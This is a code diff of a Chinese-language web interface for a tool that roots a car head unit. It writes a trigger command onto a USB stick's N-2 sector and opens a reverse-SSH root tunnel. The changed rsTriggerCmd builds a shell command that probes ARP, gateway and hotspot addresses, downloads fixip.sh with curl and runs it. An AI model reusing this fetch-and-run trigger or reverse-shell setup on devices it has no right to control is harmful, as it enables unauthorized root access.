@@ -1006,7 +1006,7 @@ exit</code><button type="button" class="copy-btn" data-action="copy" data-label=
               <button type="button" class="btn ghost" data-action="rs-stop" id="rsStopBtn">停止后台服务</button>
             </div>
             <div id="rsOpStatus" class="rs-info"></div>
-            <div class="rs-info">用法：插好专用 U 盘 → 点「一键制作 U 盘并启动 SSH」→ 把 U 盘插到车机 USB 口，等 3~5 秒再拔出 → 状态栏「车机隧道 2200：已连通」后点「进入 Root SSH」，或直接使用 ②~⑤ 页。换 Wi-Fi 后需要重新制作 U 盘。</div>
+            <div class="rs-info">用法：插好专用 U 盘 → 点「一键制作 U 盘并启动 SSH」→ 把 U 盘插到车机 USB 口，等 3~10 秒再拔出 → 状态栏「车机隧道 2200：已连通」后点「进入 Root SSH」，或直接使用 ②~⑤ 页。触发命令不写死电脑 IP，车机会自动发现电脑（ARP / 网关 / 常见热点 / 同网段扫描），换 Wi-Fi 或换网段无需重做 U 盘；服务监听全部网卡，无需挑网卡。</div>
           </section>
         </div>
         <aside class="col-side">
@@ -2832,8 +2832,10 @@ function rsShortVal(v, n) {
   return s.length > (n || 24) ? s.slice(0, n || 24) + "…" : s;
 }
 function rsTriggerCmd(ip) {
-  const port = rsState().http_port || 8000;
-  return "/bin/sh -c 'for H in " + ip + "; do curl -fsS -m 3 -o /home/tesla/fixip.sh http://$H:" + port + "/fixip.sh && break; done; chmod 755 /home/tesla/fixip.sh && sh /home/tesla/fixip.sh'";
+  const st = rsState();
+  if (st.trigger) return st.trigger;
+  const port = st.http_port || 8000;
+  return "/bin/sh -c 'F=/home/tesla/fixip.sh;for H in $(ip neigh|awk \"$5==\\\"MAC\\\"{print $1}\") $(ip route|awk \"/default/{print $3}\") 172.20.10.1 192.168.137.1 192.168.43.1;do curl -fsS -m 1 -o $F \"http://$H:" + port + "/fixip.sh?t=TOKEN\"&&break;done;[ -s $F ]&&sh $F'";
 }
 function rsJoinPath(dir, name) {
   if (name.charAt(0) === "/") return name;
@@ -3079,7 +3081,7 @@ function rsRenderChannel() {
         (nic.private === false ? '<span class="tag amber">非 RFC1918 私网</span>' : "") +
         '<div style="margin-top:7px">触发命令（将写入 U 盘 N-2 扇区）：</div>' +
         '<div class="vcode" style="margin-top:6px"><code>' + rsH(rsTriggerCmd(nic.ip)) + '</code></div>' +
-        '<div style="margin-top:6px">多网卡 / VPN 时请选与车机同一 Wi-Fi 的网卡；换 Wi-Fi 后需要重新制作 U 盘。</div>';
+        '<div style="margin-top:6px">自动发现模式：触发命令不写死 IP，车机按 ARP / 默认网关 / 常见热点 / 同网段扫描自动找到本机；HTTP:8000 与反向 SSH:2222 监听全部网卡。换 Wi-Fi、换网段、换电脑（重新制作 U 盘即可）都能连上，不必挑选网卡。</div>';
     }
   }
   const dev = rsSelectedDisk();
@@ -3193,7 +3195,7 @@ function rsOpenMakeModal() {
   S.modal = {
     type: "rs-confirm", kind: "rs-make", danger: true, icon: "bolt",
     title: "一键制作 U 盘并启动 SSH？",
-    desc: "会启动 HTTP / 反向 SSH 服务，并把出发命令写入 U 盘整盘 N-2 扇区；写入前自动备份原扇区。",
+    desc: "会启动 HTTP / 反向 SSH 服务（监听全部网卡），并把自动发现触发命令写入 U 盘 N-2 扇区；写入前自动备份原扇区。",
     confirmLabel: "确认制作并写入",
     bodyHtml:
       '<div class="msum">' +
@@ -3203,7 +3205,7 @@ function rsOpenMakeModal() {
         '<div><span>服务端口</span><b>HTTP ' + (st.http_port || 8000) + ' · 反向 SSH ' + (st.rev_port || 2222) + ' · 隧道 2200</b></div>' +
         '<div><span>触发命令</span><code class="msum-cmd">' + rsH(trig) + '</code></div>' +
       '</div>' +
-      '<div class="mwarn">' + ic("alert", 14) + '<span>请再次确认设备名称与容量无误；写入与回读期间不要拔出 U 盘。确认后会弹出系统管理员授权窗口；制作完成后把 U 盘插到车机 USB 口，等 3~5 秒再拔出。</span></div>',
+      '<div class="mwarn">' + ic("alert", 14) + '<span>请再次确认设备名称与容量无误；写入与回读期间不要拔出 U 盘。确认后会弹出系统管理员授权窗口；制作完成后把 U 盘插到车机 USB 口，等 3~10 秒再拔出（首次自动发现最多约 30 秒）。</span></div>',
   };
   renderModal();
 }
@@ -3224,7 +3226,7 @@ async function rsDoMake() {
   }
   S.rs.opBusy = false;
   if (res && res.ok) {
-    S.rs.opText = "U 盘制作完成（N-2 扇区已写入并回读校验）。把 U 盘插到车机 USB 口，等 3~5 秒再拔出；隧道会自动建立。";
+    S.rs.opText = "U 盘制作完成（N-2 扇区已写入并回读校验）。把 U 盘插到车机 USB 口，等 3~10 秒再拔出；车机会自动发现电脑并建立隧道（首次扫描最多约 30 秒）。";
     S.rs.demoUsbWritten = true;
     rsLog("U 盘制作成功：" + (res.trigger_bytes || trigBytes(res.trigger)) + "B 触发命令；服务已启动");
     if (res.meta) {
@@ -3232,7 +3234,7 @@ async function rsDoMake() {
       if (i >= 0) S.backups[i] = res.meta; else S.backups.unshift(res.meta);
       renderAll();
     }
-    toast("制作成功！只写 N-2 扇区，未清空 U 盘。插到车机等 3~5 秒再拔掉。", "success");
+    toast("制作成功！只写 N-2 扇区，未清空 U 盘。插到车机等 3~10 秒再拔掉，车机会自动发现电脑。", "success");
     if (res.status) rsHandleStatusUpdate(res.status); else await rsRefreshStatus();
   } else {
     const err = (res && res.error) || "制作失败";
